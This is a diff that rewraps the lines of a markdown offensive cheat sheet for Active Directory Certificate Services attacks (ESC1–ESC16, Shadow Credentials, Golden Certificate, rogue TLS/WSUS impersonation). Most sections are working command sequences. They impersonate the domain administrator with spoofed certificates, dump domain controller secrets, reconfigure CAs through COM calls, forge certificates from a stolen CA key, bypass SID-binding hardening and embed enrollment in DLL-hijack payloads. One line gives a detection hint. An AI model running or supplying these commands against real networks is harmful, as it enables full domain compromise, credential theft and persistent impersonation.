@@ -15,15 +15,18 @@ certipy find -u user@domain.local -p pass -dc-ip <dc_ip> -vulnerable -json -outp
 .\Certify.exe templates        # all templates
 ```
 
-Output shows: CA name, template name, ESC class, enrollment rights, vulnerable flags.
+Output shows: CA name, template name, ESC class, enrollment rights, vulnerable
+flags.
 
 ---
 
 ## ESC1 — Enrollee-Supplied SAN
 
-Template allows enrollee to specify Subject Alternative Name → request cert as DA.
+Template allows enrollee to specify Subject Alternative Name → request cert as
+DA.
 
-**Requirements**: `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` on template + enrollment permission.
+**Requirements**: `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` on template + enrollment
+permission.
 
 ```bash
 # Request cert with DA UPN in SAN
@@ -46,7 +49,8 @@ impacket-secretsdump domain.local/administrator@<dc_ip> -hashes :NTLM
 
 ## ESC2 — Any Purpose / SubCA Template
 
-Template has `Any Purpose` EKU or no EKU → can be used for anything including client auth.
+Template has `Any Purpose` EKU or no EKU → can be used for anything including
+client auth.
 
 ```bash
 # Same flow as ESC1 — request with -upn flag
@@ -59,7 +63,8 @@ certipy auth -pfx administrator.pfx -domain domain.local -username administrator
 
 ## ESC3 — Certificate Request Agent
 
-Enroll in template with `Certificate Request Agent` EKU → use that cert to enroll on behalf of any user in another template.
+Enroll in template with `Certificate Request Agent` EKU → use that cert to
+enroll on behalf of any user in another template.
 
 ```bash
 # Step 1: Get agent certificate
@@ -77,7 +82,8 @@ certipy auth -pfx administrator.pfx -domain domain.local -username administrator
 
 ## ESC4 — Writable Template ACL
 
-Current user has `WriteProperty`/`WriteDacl`/`GenericAll` on template → modify it to allow ESC1.
+Current user has `WriteProperty`/`WriteDacl`/`GenericAll` on template → modify
+it to allow ESC1.
 
 ```bash
 # Modify template to add ENROLLEE_SUPPLIES_SUBJECT flag
@@ -97,7 +103,8 @@ certipy template -u user@domain.local -p pass -template '<template>' -configurat
 
 ## ESC6 — EDITF_ATTRIBUTESUBJECTALTNAME2 on CA
 
-CA has this flag set → ANY template with client auth EKU allows enrollee-supplied SAN, even without the template flag.
+CA has this flag set → ANY template with client auth EKU allows
+enrollee-supplied SAN, even without the template flag.
 
 ```bash
 # Check flag
@@ -109,21 +116,27 @@ certipy req -u user@domain.local -p pass -ca '<CA>' -template 'User' \
 certipy auth -pfx administrator.pfx -domain domain.local -username administrator
 ```
 
-**Post-May-2022 SID extension (the ESC6-alone trap).** Patched CAs embed the *requester's* SID in
-`szOID_NTDS_CA_SECURITY_EXT`, and a Full-Enforcement KDC binds on it — so a SAN-spoofed cert still
-authenticates as *you*, and `certipy auth` aborts with `Object SID mismatch between certificate and
+**Post-May-2022 SID extension (the ESC6-alone trap).** Patched CAs embed the
+*requester's* SID in
+`szOID_NTDS_CA_SECURITY_EXT`, and a Full-Enforcement KDC binds on it — so a
+SAN-spoofed cert still
+authenticates as *you*, and `certipy auth` aborts with `Object SID mismatch
+between certificate and
 user`. Two fixes:
 
-- **Embed the victim SID** (ESC6 lets you supply arbitrary SAN incl. the SID URL):
+- **Embed the victim SID** (ESC6 lets you supply arbitrary SAN incl. the SID
+  URL):
 
   ```bash
   certipy req ... -upn administrator@domain.local -sid S-1-5-21-<dom>-500
   ```
 
   Cert now carries UPN + Administrator's SID → passes both certipy's check and the KDC.
-- **Chain with ESC16** (below) to disable the SID extension globally, then no `-sid` needed.
+- **Chain with ESC16** (below) to disable the SID extension globally, then no
+  `-sid` needed.
 
-If `certipy auth` still refuses on SID, extract PEM and use impacket's PKINIT support:
+If `certipy auth` still refuses on SID, extract PEM and use impacket's PKINIT
+support:
 
 ```bash
 certipy cert -pfx administrator.pfx -nokey -out adm.crt; certipy cert -pfx administrator.pfx -nocert -out adm.key
@@ -134,14 +147,20 @@ impacket-getTGT -cert-pem adm.crt -key-pem adm.key -dc-ip <dc> domain.local/admi
 
 ## ESC7 — CA Manager / Officer Rights
 
-`ManageCA` (CA Administrator) or `ManageCertificates` (Officer) on the CA. Two exploitation routes;
-pick by which right you hold. A gMSA/service account is a common holder — read its password first
-(`nxc ldap --gmsa`, needs the `PrincipalsAllowedToReadPassword` principal), then PtH.
+`ManageCA` (CA Administrator) or `ManageCertificates` (Officer) on the CA. Two
+exploitation routes;
+pick by which right you hold. A gMSA/service account is a common holder — read
+its password first
+(`nxc ldap --gmsa`, needs the `PrincipalsAllowedToReadPassword` principal), then
+PtH.
 
 **Route A — ManageCA → reconfigure CA to ESC6 (cleanest, no officer/approval).**
-Enabling EDITF needs writing the policy-module registry. `certutil -setreg` **requires local admin**
-(fails `requires elevation`) even for a CA admin — so use the **COM API `ICertAdmin2::SetConfigEntry`**,
-which only checks ManageCA. ManageCA can also stop/start CertSvc (`sc.exe`), which `Restart-Service`
+Enabling EDITF needs writing the policy-module registry. `certutil -setreg`
+**requires local admin**
+(fails `requires elevation`) even for a CA admin — so use the **COM API
+`ICertAdmin2::SetConfigEntry`**,
+which only checks ManageCA. ManageCA can also stop/start CertSvc (`sc.exe`),
+which `Restart-Service`
 may not. Run from any shell as the ManageCA principal (e.g. WinRM as the gMSA):
 
 ```powershell
@@ -150,7 +169,8 @@ $CA.SetConfigEntry($C,"PolicyModules\CertificateAuthority_MicrosoftDefault.Polic
 sc.exe stop certsvc; sc.exe start certsvc
 ```
 
-Then enroll as a *Domain User* account (the gMSA is usually in Domain Computers, not Users → can't
+Then enroll as a *Domain User* account (the gMSA is usually in Domain Computers,
+not Users → can't
 enroll `User`) with `-upn administrator -sid <admin-sid>` (see ESC6).
 
 **Route B — ManageCA → add Officer → approve SubCA request.**
@@ -165,17 +185,21 @@ echo y | certipy req -u <you>@dom -p pass -ca '<CA>' -retrieve <id>
 
 Gotchas that cause `Insufficient permissions to issue certificate`:
 
-- **Officer rights need a CertSvc restart** to load — after `-add-officer`, restart the CA.
-- The issuing principal needs **both** ManageCertificates (officer) **and** `Certificate Service DCOM
+- **Officer rights need a CertSvc restart** to load — after `-add-officer`,
+  restart the CA.
+- The issuing principal needs **both** ManageCertificates (officer) **and**
+  `Certificate Service DCOM
   Access` (contains Authenticated Users by default). An explicit `Deny Certificate Manager` ACE on the
   gMSA overrides its Allow — approve as the *added officer*, not the gMSA.
-- Verify state on the CA: `certutil -getreg CA\Security` (officer ACEs), `certutil -getreg CA\OfficerRights`.
+- Verify state on the CA: `certutil -getreg CA\Security` (officer ACEs),
+  `certutil -getreg CA\OfficerRights`.
 
 ---
 
 ## ESC8 — NTLM Relay to ADCS Web Enrollment
 
-Relay NTLM auth to ADCS HTTP endpoint → obtain certificate for any relaying principal.
+Relay NTLM auth to ADCS HTTP endpoint → obtain certificate for any relaying
+principal.
 
 ```bash
 # Setup relay (see ntlm-relay.md)
@@ -197,7 +221,8 @@ impacket-secretsdump -k -no-pass domain.local/'<dc_hostname>$'@<dc_ip>
 
 ## Shadow Credentials
 
-Write `msDS-KeyCredentialLink` attribute to target → authenticate as target via PKINIT (no cert template needed, no CA needed).
+Write `msDS-KeyCredentialLink` attribute to target → authenticate as target via
+PKINIT (no cert template needed, no CA needed).
 
 **Requirements**: `GenericWrite`/`GenericAll` on target account.
 
@@ -234,9 +259,13 @@ crackmapexec smb <subnet>/24 -u user -H NTLM --local-auth
 
 ## ESC9 — No Security Extension (CT_FLAG_NO_SECURITY_EXTENSION)
 
-Template has `msPKI-Enrollment-Flag` containing `CT_FLAG_NO_SECURITY_EXTENSION` (0x80000). Combined with weak certificate mapping (`StrongCertificateBindingEnforcement=0` or `CertificateMappingMethods=0x04`), allows impersonation via UPN manipulation.
+Template has `msPKI-Enrollment-Flag` containing `CT_FLAG_NO_SECURITY_EXTENSION`
+(0x80000). Combined with weak certificate mapping
+(`StrongCertificateBindingEnforcement=0` or `CertificateMappingMethods=0x04`),
+allows impersonation via UPN manipulation.
 
-**Requirements**: `GenericWrite` on target user + vulnerable mapping configuration on DC.
+**Requirements**: `GenericWrite` on target user + vulnerable mapping
+configuration on DC.
 
 ```bash
 # 1. Write shadow credentials to get target's current state (optional backup)
@@ -252,7 +281,8 @@ certipy req -u <victim_user>@domain.local -hashes :<victim_hash> -ca '<CA>' \
 certipy auth -pfx <victim_user>.pfx -domain domain.local -username administrator -dc-ip <dc_ip>
 ```
 
-**Detection**: Monitor for UPN changes (Event ID 4738) followed by certificate enrollment.
+**Detection**: Monitor for UPN changes (Event ID 4738) followed by certificate
+enrollment.
 
 ---
 
@@ -272,13 +302,16 @@ certipy auth -pfx administrator.pfx -domain domain.local -username administrator
 
 ### Case 2: CertificateMappingMethods includes UPN mapping (0x04)
 
-Same approach — exploits the fact that SChannel authentication maps certificates to users based on UPN without verifying the SID in the certificate.
+Same approach — exploits the fact that SChannel authentication maps certificates
+to users based on UPN without verifying the SID in the certificate.
 
 ---
 
 ## ESC11 — NTLM Relay to ICPR (RPC Certificate Enrollment)
 
-Similar to ESC8 but targets the RPC-based enrollment interface (MS-ICPR) instead of HTTP. Exploitable when the CA does not enforce `IF_ENFORCEENCRYPTICERTREQUEST` flag.
+Similar to ESC8 but targets the RPC-based enrollment interface (MS-ICPR) instead
+of HTTP. Exploitable when the CA does not enforce
+`IF_ENFORCEENCRYPTICERTREQUEST` flag.
 
 ```bash
 # Check if CA RPC interface lacks encryption enforcement
@@ -299,9 +332,12 @@ impacket-secretsdump -k -no-pass domain.local/<dc_hostname>$@<dc_fqdn>
 
 ## ESC13 — Issuance Policy OID Group Link
 
-Certificate template has an issuance policy OID that maps to a universal group. Enrolling in the template grants effective membership in that group via the certificate's policy extension.
+Certificate template has an issuance policy OID that maps to a universal group.
+Enrolling in the template grants effective membership in that group via the
+certificate's policy extension.
 
-**Requirements**: Enrollment rights on the vulnerable template + template has issuance policy linked to a privileged group.
+**Requirements**: Enrollment rights on the vulnerable template + template has
+issuance policy linked to a privileged group.
 
 ```bash
 # Identify ESC13 — certipy find shows linked group
@@ -321,9 +357,15 @@ certipy auth -pfx user.pfx -domain domain.local -username user -dc-ip <dc_ip>
 
 ## ESC15 — EKUwu / Application Policy Injection (CVE-2024-49019)
 
-Schema Version 1 templates with `ENROLLEE_SUPPLIES_SUBJECT` allow the enrollee to smuggle application policies into the CSR. The CA copies them into the issued cert, and Windows PKI prefers Application Policies over the template's EKU list — so a template with only `Server Authentication` (or any non-client-auth) EKU can yield a `Client Authentication` cert usable for PKINIT.
+Schema Version 1 templates with `ENROLLEE_SUPPLIES_SUBJECT` allow the enrollee
+to smuggle application policies into the CSR. The CA copies them into the issued
+cert, and Windows PKI prefers Application Policies over the template's EKU list
+— so a template with only `Server Authentication` (or any non-client-auth) EKU
+can yield a `Client Authentication` cert usable for PKINIT.
 
-**Requirements**: enrollment on a schema v1 template with `ENROLLEE_SUPPLIES_SUBJECT`. Patched by Microsoft on 2024-11-12; unpatched DCs remain vulnerable.
+**Requirements**: enrollment on a schema v1 template with
+`ENROLLEE_SUPPLIES_SUBJECT`. Patched by Microsoft on 2024-11-12; unpatched DCs
+remain vulnerable.
 
 ```bash
 # Identify (certipy tags ESC15 explicitly)
@@ -337,13 +379,16 @@ certipy req -u user@domain.local -p pass -ca '<CA>' -template '<v1-template>' \
 certipy auth -pfx administrator.pfx -domain domain.local -username administrator -dc-ip <dc_ip>
 ```
 
-Other useful `-application-policies` values: `Certificate Request Agent` (chain into ESC3), `Code Signing`.
+Other useful `-application-policies` values: `Certificate Request Agent` (chain
+into ESC3), `Code Signing`.
 
 ---
 
 ## ESC14 — Explicit Certificate Mapping (altSecurityIdentities)
 
-Abuses explicit certificate mapping configured via `altSecurityIdentities` attribute. If you can write to this attribute on a target, you can map your own certificate to authenticate as that target.
+Abuses explicit certificate mapping configured via `altSecurityIdentities`
+attribute. If you can write to this attribute on a target, you can map your own
+certificate to authenticate as that target.
 
 ```bash
 # Requires GenericWrite/GenericAll on target user/computer
@@ -359,9 +404,12 @@ certipy auth -pfx attacker.pfx -domain domain.local -username <target> -dc-ip <d
 
 ## ESC16 — SID Security Extension Globally Disabled
 
-The CA has `szOID_NTDS_CA_SECURITY_EXT` (`1.3.6.1.4.1.311.25.2`) in its policy `DisableExtensionList`
-→ **no** cert it issues carries the requester SID. Every issued cert then authenticates purely by
-UPN/SAN, defeating the May-2022 hardening for the whole CA. Pairs with ESC6 (or any SAN control) to
+The CA has `szOID_NTDS_CA_SECURITY_EXT` (`1.3.6.1.4.1.311.25.2`) in its policy
+`DisableExtensionList`
+→ **no** cert it issues carries the requester SID. Every issued cert then
+authenticates purely by
+UPN/SAN, defeating the May-2022 hardening for the whole CA. Pairs with ESC6 (or
+any SAN control) to
 impersonate anyone without needing `-sid`.
 
 ```powershell
@@ -381,7 +429,8 @@ certipy auth -pfx administrator.pfx -dc-ip <dc>   # cert has no SID → KDC maps
 
 ## Golden Certificate (ESC5 — CA Key Compromise)
 
-If the CA private key is compromised (admin access to CA server), forge any certificate indefinitely.
+If the CA private key is compromised (admin access to CA server), forge any
+certificate indefinitely.
 
 ```bash
 # Backup CA cert + private key (requires admin on CA)
@@ -396,13 +445,18 @@ certipy forge -ca-pfx ca.pfx -upn administrator@domain.local -subject 'CN=Admini
 certipy auth -pfx administrator_forged.pfx -domain domain.local -username administrator -dc-ip <dc_ip>
 ```
 
-**Persistence value**: survives krbtgt reset, user password changes. Only invalidated by CA re-key (extremely rare).
+**Persistence value**: survives krbtgt reset, user password changes. Only
+invalidated by CA re-key (extremely rare).
 
 ---
 
 ## ADCS for TLS Service Impersonation (non-PKINIT)
 
-When a template has **EnrolleeSuppliesSubject + Server Authentication EKU** but **no Client Authentication EKU**, the issued cert cannot be used for PKINIT, Schannel LDAP auth, or PassTheCert. However, it is the exact material needed to impersonate any HTTPS service that clients validate against the enterprise CA trust chain.
+When a template has **EnrolleeSuppliesSubject + Server Authentication EKU** but
+**no Client Authentication EKU**, the issued cert cannot be used for PKINIT,
+Schannel LDAP auth, or PassTheCert. However, it is the exact material needed to
+impersonate any HTTPS service that clients validate against the enterprise CA
+trust chain.
 
 ### Target services
 
@@ -466,7 +520,8 @@ REM < NUL: prevent interactive prompts from blocking in automated contexts
 
 ### Alternative: DLL/script execution as enrolled user
 
-When the enrolled user is accessed indirectly (e.g., via scheduled task DLL hijack), embed the certreq call in the payload. Critical flags:
+When the enrolled user is accessed indirectly (e.g., via scheduled task DLL
+hijack), embed the certreq call in the payload. Critical flags:
 
 - **`-f`**: prevents overwrite confirmation prompt
 - **`< NUL`**: prevents stdin blocking in non-interactive contexts
@@ -497,7 +552,8 @@ With a valid TLS cert for a service hostname:
 2. Stand up rogue service with the cert (HTTPS on expected port)
 3. Trigger client connection (WSUS scan, SCCM policy refresh, etc.)
 
-→ Full WSUS attack chain: see [ad-services-abuse.md §Rogue WSUS](ad-services-abuse.md)
+→ Full WSUS attack chain: see [ad-services-abuse.md §Rogue
+WSUS](ad-services-abuse.md)
 
 ### Key distinction from ESC1
 
